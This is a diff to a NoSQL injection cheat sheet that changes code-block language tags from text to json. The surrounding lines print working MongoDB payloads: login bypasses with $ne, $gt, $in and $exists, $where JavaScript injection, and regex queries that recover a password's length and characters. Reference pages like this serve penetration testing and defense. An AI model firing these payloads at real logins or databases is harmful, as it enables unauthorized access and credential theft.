@@ -40,7 +40,7 @@ NoSQL injection occurs when input changes a datastore query's structure or expre
 <summary>MongoDB Auth Bypass</summary>
 
 {% code title="Not-equal operator bypass (JSON)" overflow="wrap" %}
-```text
+```json
 {"username": {"$ne": ""}, "password": {"$ne": ""}}
 ```
 {% endcode %}
@@ -52,7 +52,7 @@ username[$ne]=&password[$ne]=
 {% endcode %}
 
 {% code title="Greater-than operator bypass" overflow="wrap" %}
-```text
+```json
 {"username": {"$gt": ""}, "password": {"$gt": ""}}
 ```
 {% endcode %}
@@ -64,13 +64,13 @@ username[$regex]=.*&password[$regex]=.*
 {% endcode %}
 
 {% code title="$in operator with common usernames" overflow="wrap" %}
-```text
+```json
 {"username": {"$in": ["admin", "root"]}, "password": {"$ne": ""}}
 ```
 {% endcode %}
 
 {% code title="$exists check bypass" overflow="wrap" %}
-```text
+```json
 {"username": "admin", "password": {"$exists": true}}
 ```
 {% endcode %}
@@ -82,31 +82,31 @@ username[$regex]=.*&password[$regex]=.*
 <summary>Operator Injection</summary>
 
 {% code title="$where JavaScript injection" overflow="wrap" %}
-```text
+```json
 {"$where": "this.username == 'admin'"}
 ```
 {% endcode %}
 
 {% code title="$where always-true function" overflow="wrap" %}
-```text
+```json
 {"$where": "function() { return true; }"}
 ```
 {% endcode %}
 
 {% code title="Regex prefix matching" overflow="wrap" %}
-```text
+```json
 {"username": {"$regex": "^adm"}}
 ```
 {% endcode %}
 
 {% code title="Range query manipulation" overflow="wrap" %}
-```text
+```json
 {"price": {"$gt": 0, "$lt": 1}}
 ```
 {% endcode %}
 
 {% code title="$or operator for multiple users" overflow="wrap" %}
-```text
+```json
 {"$or": [{"username": "admin"}, {"username": "root"}]}
 ```
 {% endcode %}
@@ -130,13 +130,13 @@ username=admin&password[$regex]=^ab
 {% endcode %}
 
 {% code title="Determine password length" overflow="wrap" %}
-```text
+```json
 {"username": "admin", "password": {"$regex": "^.{8}$"}}
 ```
 {% endcode %}
 
 {% code title="Find usernames by length" overflow="wrap" %}
-```text
+```json
 {"username": {"$regex": "^.{0,5}$"}}
 ```
 {% endcode %}
